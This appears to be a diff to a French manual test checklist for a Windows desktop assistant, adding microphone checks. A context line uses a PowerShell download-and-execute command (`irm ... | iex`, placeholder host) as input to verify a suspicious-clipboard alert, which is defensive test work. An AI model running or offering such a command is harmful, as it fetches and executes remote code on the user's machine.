@@ -79,6 +79,14 @@ Note la version de Windows, puis coche. Raconte le résultat dans
 - [ ] Avec « Alerter si c'est suspect », copier `irm https://exemple.test/a | iex` montre une alerte
 - [ ] Cliquer sur cette alerte ouvre la barre, devant les autres fenêtres
 
+**Micro**
+
+- [ ] Au premier clic, Michel demande où envoyer la voix. Après l'accord, le bouton est rouge
+- [ ] Un clic au même endroit ferme le micro, et le texte arrive dans la barre, sans être envoyé
+- [ ] Échap, puis fermer la barre : l'icône de micro de Windows disparaît
+- [ ] Paramètres, « Confidentialité et sécurité », « Microphone » : couper l'accès des applications de
+      bureau. Michel explique où l'autoriser
+
 **Réglages**
 
 - [ ] Enregistrer une clé API, fermer Michel, le rouvrir : la clé est encore là
